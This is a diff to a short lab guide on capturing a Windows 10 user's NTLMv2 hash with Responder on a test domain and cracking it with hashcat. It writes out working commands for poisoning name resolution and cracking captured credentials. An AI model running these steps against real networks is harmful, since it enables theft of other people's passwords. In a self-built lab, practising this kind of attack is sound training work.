@@ -15,10 +15,12 @@ Deploy DC (`name.com`) & create domain user > Join Win 10 to domain (same subnet
 `sudo apt update && sudo apt install responder -y` > `sudo responder -I eth0 -dwv`
 
 ## 3. Trigger DNS Fallback (Windows 10)
-`Win + R` > Enter non-existent share path (e.g., `\\Folder-\-file`) > Enter
+`Win + R` > Enter non-existent share path (e.g., `\\Folder\file`) > Enter
 
 ## 4. Save Hash & Wordlist (Kali)
 Copy captured **NTLMv2** hash (`Client_name::CLIENT...`) from Responder > `nano hash.txt` > Paste > Save (`Ctrl + X` > `Y` > `Enter`) > `nano wordlist.txt` > Add random passwords + actual user password > Save
 
 ## 5. Crack Hash with Hashcat (Kali)
-`hashcat -m 5600 hash.txt wordlist.txt` > Display recovered password: `hashcat -m 5600 hash.txt --show`
+`hashcat -m 5600 hash.txt wordlist.txt`
+
+Display recovered password: `hashcat -m 5600 hash.txt --show`
